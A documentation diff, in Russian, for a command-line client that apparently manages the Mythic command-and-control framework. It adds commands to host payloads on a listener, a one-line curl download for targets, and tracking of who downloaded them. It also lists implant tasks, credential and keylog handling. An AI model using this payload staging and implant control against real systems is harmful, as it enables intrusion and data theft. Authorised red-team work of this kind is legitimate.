@@ -18,6 +18,9 @@ mythic-management upload 1 ./tool /tmp/tool                                     
 mythic-management download 1 /etc/os-release --output .                               # файл с узла
 mythic-management task create 1 ls --arg path=/etc --arg depth=0                      # команда с параметрами
 mythic-management command params poseidon upload                                      # какие у команды параметры
+mythic-management host add --profile http --payload <uuid> --url upd/<uuid> --alert   # нагрузка на слушателе: адрес, sha256
+mythic-management host add --profile http --file ./tool --url tools/<uuid>            # свой файл на слушателе
+mythic-management host list                                                           # что размещено и по каким адресам
 mythic-management profile params http                                                 # какие параметры у профиля
 mythic-management attack add 12 T1059.004                                             # техника MITRE у задачи
 mythic-management tag add --type "Домен контроллер" --callback 3 --source recon       # метка на маяке
@@ -62,7 +65,7 @@ mythic-management tag add --type "Домен контроллер" --callback 3 
 | `artifact` | `list`, `add`, `resolve <номер>` |
 | `credential` | `list`, `add`, `update`, `remove <номер>` |
 | `keylog` | `list` |
-| `host` | `add`, `remove` — файл на слушателе; отдаёт не каждый профиль, ответ содержит `served` |
+| `host` | `list` — размещённые файлы: адреса, размер, предупреждать ли при скачивании (`alert_on_download`), число скачиваний (`downloads`) и последнее (`last_download` — кто и когда скачал); `add` — разместить файл на слушателе (`--payload <uuid>` — файл нагрузки из панели, `--file` — файл на диске или agent_file_id), цель скачивает его одной командой (`curl -fsSL <адрес> -o <файл>`), ответ содержит `urls`, `served` (дождано: по адресу отдаётся уже новый файл), `sha256`, `size`; путь у каждого размещения новый; `remove` — убрать файл со слушателя по пути. Отдаёт не каждый профиль (http отдаёт). Размещённый файл живёт, пока жив экземпляр: панель помнит его и при каждом старте сервера профиля раздаёт заново |
 | `token` | `api-list`, `api-create`, `api-remove` — токены API; `list`, `remove` — маркеры доступа узлов |
 | `operation` | `show`, `list`, `create`, `use`, `update` — имя, баннер, канал, вебхук, завершить, удалить, `log-list`, `log-add`, `log-resolve` — журнал операции, `webhook-test` — сообщение вебхуку операции |
 | `operator` | `list`, `add`, `status` — включить, назначить админом, удалить, `password`, `preferences`, `secrets`, `member-list`, `member-add`, `member-remove` |
@@ -102,8 +105,7 @@ mythic-management tag add --type "Домен контроллер" --callback 3 
 Известные особенности панели 3.4: `task reissue` (и мутация `reissue_task_handler`) не реализованы —
 панель отвечает `Function not implemented`; проверки сервисов-потребителей (`service test-log`,
 `service test-webhook`) без работающего подписанного сервиса панель ждёт полминуты и отказывает,
-поэтому команда сначала проверяет подписку; `host add` панель принимает, но профиль http файл
-по адресу не отдаёт — ответ содержит `served: false`; задачу с запрещённой командой
+поэтому команда сначала проверяет подписку; задачу с запрещённой командой
 (`command disable-add`) панель не находит, а не блокирует; OPSEC-проверка профиля http требует в
 `callback_host` схему (`http://…`) — адрес без схемы она отклоняет словами про порт.
 
